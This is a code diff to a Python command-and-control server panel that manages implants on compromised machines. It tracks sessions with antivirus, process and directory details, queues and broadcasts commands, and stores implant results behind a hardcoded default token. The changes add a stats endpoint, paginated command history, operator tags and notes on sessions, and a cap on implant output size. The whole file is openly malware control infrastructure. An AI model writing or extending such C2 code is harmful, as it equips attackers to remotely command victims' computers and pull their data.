@@ -17,7 +17,8 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from socketserver import StreamRequestHandler, ThreadingTCPServer
 from urllib.parse import parse_qs, unquote, urlparse
 
-VERSION = "2.2.0"
+VERSION = "2.4.0"
+START_TIME = time.time()
 TOKEN = os.environ.get("PANEL_TOKEN", "wta-admin-8443")
 C2_HOST = os.environ.get("C2_HOST", "0.0.0.0")
 C2_PORT = int(os.environ.get("C2_PORT", "8443"))
@@ -39,6 +40,8 @@ class Session:
         self.pending = queue.Queue()
         self.waiters = {}
         self.history = []
+        self.tags = []
+        self.note = ""
         self.lock = threading.RLock()
 
     def summary(self):
@@ -59,6 +62,10 @@ class Session:
             "av": self.info.get("av", "-"),
             "pwd": self.info.get("pwd", "-"),
             "pid": self.info.get("pid", "-"),
+            "agent_ver": self.info.get("agent_ver", "?"),
+            "transport": self.transport,
+            "tags": list(self.tags),
+            "note": self.note,
             "connected_at": self.connected_at,
             "last_seen": self.last_seen,
             "queued": self.pending.qsize(),
@@ -126,11 +133,14 @@ def process_implant_result(sid, msg):
     if not sess:
         return
     rid = str(msg.get("id", ""))
+    data = str(msg.get("data", ""))
+    if len(data) > 24 * 1024 * 1024:
+        data = data[:24 * 1024 * 1024]
     result = {
         "id": rid,
         "session": sid,
         "ok": bool(msg.get("ok")),
-        "data": str(msg.get("data", "")),
+        "data": data,
         "binary": bool(msg.get("binary", False)),
         "filename": msg.get("filename", ""),
         "ts": time.time(),
@@ -366,6 +376,19 @@ class PanelHandler(BaseHTTPRequestHandler):
             items.sort(key=lambda x: (x["status"] == "offline", -x["last_seen"]))
             return self._send(200, {"sessions": items})
 
+        if path == "/api/stats":
+            with state.lock:
+                sessions = list(state.sessions.values())
+            summaries = [s.summary() for s in sessions]
+            return self._send(200, {
+                "online": sum(1 for s in summaries if s["status"] == "online"),
+                "offline": sum(1 for s in summaries if s["status"] != "online"),
+                "total": len(summaries),
+                "commands": len(state.results),
+                "version": VERSION,
+                "uptime": time.time() - START_TIME,
+            })
+
         if path == "/api/audit":
             with state.lock:
                 return self._send(200, {"events": list(state.audit)})
@@ -410,6 +433,17 @@ class PanelHandler(BaseHTTPRequestHandler):
                     data["info"] = sess.info
                     data["history"] = list(sess.history)
                 return self._send(200, data)
+            if len(parts) == 4 and parts[3] == "history":
+                try:
+                    limit = int(q.get("limit", ["50"])[0])
+                    offset = int(q.get("offset", ["0"])[0])
+                except ValueError:
+                    limit, offset = 50, 0
+                limit = max(1, min(limit, 200))
+                with sess.lock:
+                    hist = list(reversed(sess.history))
+                return self._send(200, {"history": hist[offset:offset + limit], "total": len(hist)})
+
             if len(parts) == 5 and parts[3] == "result":
                 rid = parts[4]
                 with sess.lock:
@@ -475,6 +509,23 @@ class PanelHandler(BaseHTTPRequestHandler):
             state.publish("command", {"session": sid, "id": rid, "type": kind, "arg": arg})
             return self._send(200, {"id": rid, "session": sid, "queued": True,
                                     "status": "online" if sess.connected else "offline"})
+
+        if path.startswith("/api/session/") and path.endswith("/meta"):
+            sid = path.strip("/").split("/")[2]
+            with state.lock:
+                sess = state.sessions.get(sid)
+            if not sess:
+                return self._err(404, "unknown session")
+            with sess.lock:
+                tags = body.get("tags")
+                note = body.get("note")
+                if isinstance(tags, list):
+                    sess.tags = [str(t)[:32] for t in tags][:8]
+                if isinstance(note, str):
+                    sess.note = note[:500]
+                summary = sess.summary()
+            state.publish("session", {"id": sid, "status": summary["status"], "tags": summary["tags"], "note": summary["note"]})
+            return self._send(200, summary)
 
         if path == "/api/broadcast":
             kind = str(body.get("type", ""))
